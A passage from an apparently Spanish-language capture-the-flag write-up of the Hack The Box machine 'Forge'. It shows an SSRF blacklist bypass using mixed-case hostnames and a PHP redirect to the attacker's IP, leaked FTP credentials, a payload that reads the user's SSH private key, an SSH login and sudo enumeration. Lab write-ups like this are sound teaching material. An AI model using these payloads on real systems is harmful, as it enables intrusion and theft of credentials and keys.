+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">            &lt;button id=&#34;submit-remote&#34; type=&#34;submit&#34; class=&#34;submit&#34;&gt;Submit&lt;/button&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">        &lt;/form&gt;
+</span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">        `</span>;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p>Esto revela que existe otra funcionalidad que permite subidas remotas cambiando el <code>Content-Type</code> a <code>application/x-www-form-urlencoded</code>.</p>
+<p>Con esto, podríamos enviar la siguiente petición:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#d2a8ff;font-weight:bold">POST</span> <span style="color:#ff7b72">/upload</span> <span style="color:#ff7b72">HTTP</span><span style="color:#ff7b72;font-weight:bold">/</span><span style="color:#a5d6ff">1.1</span>
+</span></span><span style="display:flex;"><span>Host<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">forge.htb</span>
+</span></span><span style="display:flex;"><span>User-Agent<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0</span>
+</span></span><span style="display:flex;"><span>Accept<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8</span>
+</span></span><span style="display:flex;"><span>Accept-Language<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">en-US,en;q=0.9</span>
+</span></span><span style="display:flex;"><span>Content-Type<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">application/x-www-form-urlencoded</span>
+</span></span><span style="display:flex;"><span>Origin<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">http://forge.htb</span>
+</span></span><span style="display:flex;"><span>Connection<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">keep-alive</span>
+</span></span><span style="display:flex;"><span>Referer<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">http://forge.htb/upload</span>
+</span></span><span style="display:flex;"><span>Upgrade-Insecure-Requests<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex;"><span>Content-Length<span style="color:#ff7b72;font-weight:bold">:</span> <span style="color:#a5d6ff">31</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>url=http://127.0.0.1&amp;remote=1
+</span></span></code></pre></div><h1 id="server-side-request-forgery">
+  Server Side Request Forgery
+  <a class="heading-link" href="#server-side-request-forgery">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<h2 id="identificación-del-filtro-de-dominios">
+  Identificación del filtro de dominios
+  <a class="heading-link" href="#identificaci%c3%b3n-del-filtro-de-dominios">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Como respuesta a la petición anterior, obtenemos que la URL se encuentra en una lista negra (<code>blacklist</code>), por lo que necesitamos una forma de evadir el bloqueo.</p>
+<h2 id="bypass-de-la-blacklist">
+  Bypass de la blacklist
+  <a class="heading-link" href="#bypass-de-la-blacklist">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Una forma equivalente de escribir <code>127.0.0.1</code> es utilizando notación hexadecimal: <code>0x7F000001</code>. Si bien de esta manera eludimos el bloqueo, no podemos consultar el dominio ni el subdominio de esta forma, por lo que probamos con los siguientes parámetros:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">url</span><span style="color:#ff7b72;font-weight:bold">=</span>http://forge.htb&amp;<span style="color:#79c0ff">remote</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">1</span>
+</span></span></code></pre></div><p>Sin embargo, también aparece bloqueado. Para eludir esto, podemos escribir el dominio alternando mayúsculas, es decir, <code>forge.htB</code>.</p>
+<p>La web responde con una URL, como se muestra a continuación:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">center</span>&gt;
+</span></span><span style="display:flex;"><span>            &lt;<span style="color:#7ee787">strong</span>&gt;File uploaded successfully to the following url:&lt;/<span style="color:#7ee787">strong</span>&gt;
+</span></span><span style="display:flex;"><span>        &lt;/<span style="color:#7ee787">center</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">h1</span>&gt;        
+</span></span><span style="display:flex;"><span>        &lt;<span style="color:#7ee787">center</span>&gt;
+</span></span><span style="display:flex;"><span>            &lt;<span style="color:#7ee787">strong</span>&gt;&lt;<span style="color:#7ee787">a</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;http://forge.htb/uploads/OCS8GvFQ7qw2J33aMX9E&#34;</span>&gt;http://forge.htb/uploads/OCS8GvFQ7qw2J33aMX9E&lt;/<span style="color:#7ee787">strong</span>&gt;
+</span></span><span style="display:flex;"><span>        &lt;/<span style="color:#7ee787">center</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#7ee787">body</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#7ee787">html</span>&gt;
+</span></span></code></pre></div><p>Si consultamos el enlace con <code>curl</code>, vemos que nos muestra el código HTML de la página principal:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#a5d6ff">&#39;http://forge.htb/uploads/OCS8GvFQ7qw2J33aMX9E&#39;</span>                                                                                                                                  
+</span></span><span style="display:flex;"><span>&lt;!DOCTYPE html&gt;                                                                                                                                                                              
+</span></span><span style="display:flex;"><span>&lt;html&gt;                                                                                                                                                                                       
+</span></span><span style="display:flex;"><span>&lt;head&gt;                                                                                                                                                                                       
+</span></span><span style="display:flex;"><span>    &lt;title&gt;Gallery&lt;/title&gt;
+</span></span></code></pre></div><h2 id="pivoteo-hacia-el-panel-administrativo">
+  Pivoteo hacia el panel administrativo
+  <a class="heading-link" href="#pivoteo-hacia-el-panel-administrativo">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Aplicando el mismo bypass de mayúsculas para consultar el subdominio <code>admin.forge.htb</code>, obtenemos lo siguiente:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#a5d6ff">&#39;http://forge.htb/uploads/h0pryC38qQBN2Z4LfvAl&#39;</span>
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span><span style="color:#8b949e;font-weight:bold;font-style:italic">&lt;!DOCTYPE html&gt;</span>
+</span></span><span style="display:flex;"><span>&lt;<span style="color:#7ee787">html</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;<span style="color:#7ee787">head</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">title</span>&gt;Admin Portal&lt;/<span style="color:#7ee787">title</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#7ee787">head</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;<span style="color:#7ee787">body</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">link</span> rel<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;stylesheet&#34;</span> type<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;text/css&#34;</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/static/css/main.css&#34;</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">header</span>&gt;
+</span></span><span style="display:flex;"><span>            &lt;<span style="color:#7ee787">nav</span>&gt;
+</span></span><span style="display:flex;"><span>                &lt;<span style="color:#7ee787">h1</span> class<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;&#34;</span>&gt;&lt;<span style="color:#7ee787">a</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/&#34;</span>&gt;Portal home&lt;/<span style="color:#7ee787">a</span>&gt;&lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>                &lt;<span style="color:#7ee787">h1</span> class<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;align-right margin-right&#34;</span>&gt;&lt;<span style="color:#7ee787">a</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/announcements&#34;</span>&gt;Announcements&lt;/<span style="color:#7ee787">a</span>&gt;&lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>                &lt;<span style="color:#7ee787">h1</span> class<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;align-right&#34;</span>&gt;&lt;<span style="color:#7ee787">a</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/upload&#34;</span>&gt;Upload image&lt;/<span style="color:#7ee787">a</span>&gt;&lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>            &lt;/<span style="color:#7ee787">nav</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;/<span style="color:#7ee787">header</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">br</span>&gt;&lt;<span style="color:#7ee787">br</span>&gt;&lt;<span style="color:#7ee787">br</span>&gt;&lt;<span style="color:#7ee787">br</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">br</span>&gt;&lt;<span style="color:#7ee787">br</span>&gt;&lt;<span style="color:#7ee787">br</span>&gt;&lt;<span style="color:#7ee787">br</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">center</span>&gt;&lt;<span style="color:#7ee787">h1</span>&gt;Welcome Admins!&lt;/<span style="color:#7ee787">h1</span>&gt;&lt;/<span style="color:#7ee787">center</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#7ee787">body</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#7ee787">html</span>&gt;
+</span></span></code></pre></div><p>Encontramos un endpoint <code>/announcements</code>, cuyo contenido es el siguiente:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span><span style="color:#8b949e;font-weight:bold;font-style:italic">&lt;!DOCTYPE html&gt;</span>
+</span></span><span style="display:flex;"><span>&lt;<span style="color:#7ee787">html</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;<span style="color:#7ee787">head</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">title</span>&gt;Announcements&lt;/<span style="color:#7ee787">title</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#7ee787">head</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;<span style="color:#7ee787">body</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">link</span> rel<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;stylesheet&#34;</span> type<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;text/css&#34;</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/static/css/main.css&#34;</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">link</span> rel<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;stylesheet&#34;</span> type<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;text/css&#34;</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/static/css/announcements.css&#34;</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">header</span>&gt;
+</span></span><span style="display:flex;"><span>            &lt;<span style="color:#7ee787">nav</span>&gt;
+</span></span><span style="display:flex;"><span>                &lt;<span style="color:#7ee787">h1</span> class<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;&#34;</span>&gt;&lt;<span style="color:#7ee787">a</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/&#34;</span>&gt;Portal home&lt;/<span style="color:#7ee787">a</span>&gt;&lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>                &lt;<span style="color:#7ee787">h1</span> class<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;align-right margin-right&#34;</span>&gt;&lt;<span style="color:#7ee787">a</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/announcements&#34;</span>&gt;Announcements&lt;/<span style="color:#7ee787">a</span>&gt;&lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>                &lt;<span style="color:#7ee787">h1</span> class<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;align-right&#34;</span>&gt;&lt;<span style="color:#7ee787">a</span> href<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#34;/upload&#34;</span>&gt;Upload image&lt;/<span style="color:#7ee787">a</span>&gt;&lt;/<span style="color:#7ee787">h1</span>&gt;
+</span></span><span style="display:flex;"><span>            &lt;/<span style="color:#7ee787">nav</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;/<span style="color:#7ee787">header</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">br</span>&gt;&lt;<span style="color:#7ee787">br</span>&gt;&lt;<span style="color:#7ee787">br</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;<span style="color:#7ee787">ul</span>&gt;
+</span></span><span style="display:flex;"><span>        &lt;<span style="color:#7ee787">li</span>&gt;An internal ftp server has been setup with credentials as user:heightofsecurity123!&lt;/<span style="color:#7ee787">li</span>&gt;
+</span></span><span style="display:flex;"><span>        &lt;<span style="color:#7ee787">li</span>&gt;The /upload endpoint now supports ftp, ftps, http and https protocols for uploading from url.&lt;/<span style="color:#7ee787">li</span>&gt;
+</span></span><span style="display:flex;"><span>        &lt;<span style="color:#7ee787">li</span>&gt;The /upload endpoint has been configured for easy scripting of uploads, and for uploading an image, one can simply pass a url with ?u=<span style="color:#ffa657">&amp;lt;</span>url<span style="color:#ffa657">&amp;gt;</span>.&lt;/<span style="color:#7ee787">li</span>&gt;
+</span></span><span style="display:flex;"><span>    &lt;/<span style="color:#7ee787">ul</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#7ee787">body</span>&gt;
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#7ee787">html</span>&gt;
+</span></span></code></pre></div><h3 id="método-alternativo-de-bypass-redirección-vía-php">
+  Método alternativo de bypass (redirección vía PHP)
+  <a class="heading-link" href="#m%c3%a9todo-alternativo-de-bypass-redirecci%c3%b3n-v%c3%ada-php">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h3>
+<p>Para bypassear la <code>blacklist</code> de otra forma, también podemos realizar una redirección levantando un servidor PHP. Primero creamos un <code>index.php</code> que apunte hacia donde queremos redirigir:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">&lt;?</span>php
+</span></span><span style="display:flex;"><span>header(<span style="color:#a5d6ff">&#34;Location: http://admin.forge.htb/announcements&#34;</span>);
+</span></span><span style="display:flex;"><span><span style="color:#8b949e;font-weight:bold;font-style:italic">?&gt;</span><span style="color:#f85149">
+</span></span></span></code></pre></div><p>Levantamos el servidor con el siguiente comando:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>php -S 10.10.14.187:80
+</span></span></code></pre></div><p>Y en el parámetro donde se produce el SSRF, apuntamos hacia nuestra IP (<code>http://10.10.14.187</code>): cuando la petición visite esa página, se ejecutará la redirección hacia <code>http://admin.forge.htb/announcements</code>.</p>
+<p>De este modo encontramos las siguientes credenciales: <code>user:heightofsecurity123!</code>.</p>
+<p>Además, el anuncio confirma que el endpoint <code>/upload</code> del subdominio <code>admin.forge.htb</code> soporta el protocolo FTP.</p>
+<h2 id="explotación-del-soporte-ftp-para-lectura-de-archivos">
+  Explotación del soporte FTP para lectura de archivos
+  <a class="heading-link" href="#explotaci%c3%b3n-del-soporte-ftp-para-lectura-de-archivos">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Enviamos el siguiente payload al endpoint <code>/upload</code> de <code>forge.htb</code> para ver qué nos devuelve:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">url</span><span style="color:#ff7b72;font-weight:bold">=</span>http://admin.forge.htB/upload?u<span style="color:#ff7b72;font-weight:bold">=</span>ftp://user:heightofsecurity123!@forge.htB&amp;<span style="color:#79c0ff">remote</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">1</span>
+</span></span></code></pre></div><p>Obteniendo lo siguiente:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#a5d6ff">&#39;http://forge.htb/uploads/q5IPJVcFTTpZE5FJ9Jkd&#39;</span>
+</span></span><span style="display:flex;"><span>drwxr-xr-x    <span style="color:#a5d6ff">3</span> <span style="color:#a5d6ff">1000</span>     <span style="color:#a5d6ff">1000</span>         <span style="color:#a5d6ff">4096</span> Aug <span style="color:#a5d6ff">04</span>  <span style="color:#a5d6ff">2021</span> snap
+</span></span><span style="display:flex;"><span>-rw-r-----    <span style="color:#a5d6ff">1</span> <span style="color:#a5d6ff">0</span>        <span style="color:#a5d6ff">1000</span>           <span style="color:#a5d6ff">33</span> Dec <span style="color:#a5d6ff">20</span> 01:45 user.txt
+</span></span></code></pre></div><p>Esto parece corresponder al directorio <code>/home</code> de un usuario del sistema, por lo que intentamos apuntar hacia su <code>id_rsa</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">url</span><span style="color:#ff7b72;font-weight:bold">=</span>http://admin.forge.htB/upload?u<span style="color:#ff7b72;font-weight:bold">=</span>ftp://user:heightofsecurity123!@forge.htB/.ssh/id_rsa&amp;<span style="color:#79c0ff">remote</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">1</span>
+</span></span></code></pre></div><p>Obtenemos con éxito el <code>id_rsa</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#a5d6ff">&#39;http://forge.htb/uploads/qp2l04vA0nCR2DRKfeAS&#39;</span>
+</span></span><span style="display:flex;"><span>-----BEGIN OPENSSH PRIVATE KEY-----
+</span></span><span style="display:flex;"><span>b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAABlwAAAAdzc2gtcn
+</span></span><span style="display:flex;"><span>NhAAAAAwEAAQAAAYEAnZIO+Qywfgnftqo5as+orHW/w1WbrG6i6B7Tv2PdQ09NixOmtHR3
+</span></span><span style="display:flex;"><span>rnxHouv4/l1pO2njPf5GbjVHAsMwJDXmDNjaqZfO9OYC7K7hr7FV6xlUWThwcKo0hIOVuE
+</span></span><span style="display:flex;"><span>...
+</span></span></code></pre></div><h2 id="acceso-inicial-por-ssh">
+  Acceso inicial por SSH
+  <a class="heading-link" href="#acceso-inicial-por-ssh">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Como ya contábamos con las credenciales del usuario <code>user</code> (usadas para autenticarnos por FTP), probamos si el <code>id_rsa</code> pertenece a este mismo usuario:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh -i id_rsa user@forge.htb
+</span></span><span style="display:flex;"><span>** WARNING: connection is not using a post-quantum key exchange algorithm.
+</span></span><span style="display:flex;"><span>** This session may be vulnerable to <span style="color:#a5d6ff">&#34;store now, decrypt later&#34;</span> attacks.
+</span></span><span style="display:flex;"><span>** The server may need to be upgraded. See https://openssh.com/pq.html
+</span></span><span style="display:flex;"><span>Welcome to Ubuntu 20.04.3 LTS <span style="color:#ff7b72;font-weight:bold">(</span>GNU/Linux 5.4.0-81-generic x86_64<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span> * Documentation:  https://help.ubuntu.com
+</span></span><span style="display:flex;"><span> * Management:     https://landscape.canonical.com
+</span></span><span style="display:flex;"><span> * Support:        https://ubuntu.com/advantage
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  System information as of Sun <span style="color:#a5d6ff">20</span> Dec <span style="color:#a5d6ff">2026</span> 02:01:56 AM UTC
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  System load:           0.0
+</span></span><span style="display:flex;"><span>  Usage of /:            43.8% of 6.82GB
+</span></span><span style="display:flex;"><span>  Memory usage:          21%
+</span></span><span style="display:flex;"><span>  Swap usage:            0%
+</span></span><span style="display:flex;"><span>  Processes:             <span style="color:#a5d6ff">222</span>
+</span></span><span style="display:flex;"><span>  Users logged in:       <span style="color:#a5d6ff">0</span>
+</span></span><span style="display:flex;"><span>  IPv4 address <span style="color:#ff7b72">for</span> eth0: 10.129.103.55
+</span></span><span style="display:flex;"><span>  IPv6 address <span style="color:#ff7b72">for</span> eth0: dead:beef::a0de:adff:febc:c3f1
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#a5d6ff">0</span> updates can be applied immediately.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>The list of available updates is more than a week old.
+</span></span><span style="display:flex;"><span>To check <span style="color:#ff7b72">for</span> new updates run: sudo apt update
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Last login: Fri Aug <span style="color:#a5d6ff">20</span> 01:32:18 <span style="color:#a5d6ff">2021</span> from 10.10.14.6
+</span></span><span style="display:flex;"><span>user@forge:~$
+</span></span></code></pre></div><p>Con acceso a este usuario, podemos leer <code>user.txt</code> sin problema:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>user@forge:~$ ls
+</span></span><span style="display:flex;"><span>snap  user.txt
+</span></span><span style="display:flex;"><span>user@forge:~$ cat user.txt 
+</span></span><span style="display:flex;"><span>b1be701078d5ce6967a7c366dd2e49f7
+</span></span></code></pre></div><h1 id="escalada-de-privilegios">
+  Escalada de Privilegios
+  <a class="heading-link" href="#escalada-de-privilegios">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<h2 id="enumeración-de-permisos-sudo">
+  Enumeración de permisos sudo
+  <a class="heading-link" href="#enumeraci%c3%b3n-de-permisos-sudo">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>Al enumerar el sistema en busca de vías de escalada de privilegios, encontramos los siguientes permisos de <code>sudo</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>user@forge:~$ sudo -l
+</span></span><span style="display:flex;"><span>Matching Defaults entries <span style="color:#ff7b72">for</span> user on forge:
+</span></span><span style="display:flex;"><span>    env_reset, mail_badpass, <span style="color:#79c0ff">secure_path</span><span style="color:#ff7b72;font-weight:bold">=</span>/usr/local/sbin<span style="color:#79c0ff">\:</span>/usr/local/bin<span style="color:#79c0ff">\:</span>/usr/sbin<span style="color:#79c0ff">\:</span>/usr/bin<span style="color:#79c0ff">\:</span>/sbin<span style="color:#79c0ff">\:</span>/bin<span style="color:#79c0ff">\:</span>/snap/bin
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>User user may run the following commands on forge:
+</span></span><span style="display:flex;"><span>    <span style="color:#ff7b72;font-weight:bold">(</span>ALL : ALL<span style="color:#ff7b72;font-weight:bold">)</span> NOPASSWD: /usr/bin/python3 /opt/remote-manage.py
+</span></span></code></pre></div><h2 id="análisis-del-script-remote-managepy">
+  Análisis del script <code>remote-manage.py</code>
+  <a class="heading-link" href="#an%c3%a1lisis-del-script-remote-managepy">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h2>
+<p>El contenido del script es el siguiente:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#8b949e;font-style:italic">#!/usr/bin/env python3</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">socket</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">random</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">subprocess</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">import</span> <span style="color:#ff7b72">pdb</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>port <span style="color:#ff7b72;font-weight:bold">=</span> random<span style="color:#ff7b72;font-weight:bold">.</span>randint(<span style="color:#a5d6ff">1025</span>, <span style="color:#a5d6ff">65535</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72">try</span>:
+</span></span><span style="display:flex;"><span>    sock <span style="color:#ff7b72;font-weight:bold">=</span> socket<span style="color:#ff7b72;font-weight:bold">.</span>socket(socket<span style="color:#ff7b72;font-weight:bold">.</span>AF_INET, socket<span style="color:#ff7b72;font-weight:bold">.</span>SOCK_STREAM)
+</span></span><span style="display:flex;"><span>    sock<span style="color:#ff7b72;font-weight:bold">.</span>setsockopt(socket<span style="color:#ff7b72;font-weight:bold">.</span>SOL_SOCKET, socket<span style="color:#ff7b72;font-weight:bold">.</span>SO_REUSEADDR, <span style="color:#a5d6ff">1</span>)
+</span></span><span style="display:flex;"><span>    sock<span style="color:#ff7b72;font-weight:bold">.</span>bind((<span style="color:#a5d6ff">&#39;127.0.0.1&#39;</span>, port))
+</span></span><span style="display:flex;"><span>    sock<span style="color:#ff7b72;font-weight:bold">.</span>listen(<span style="color:#a5d6ff">1</span>)
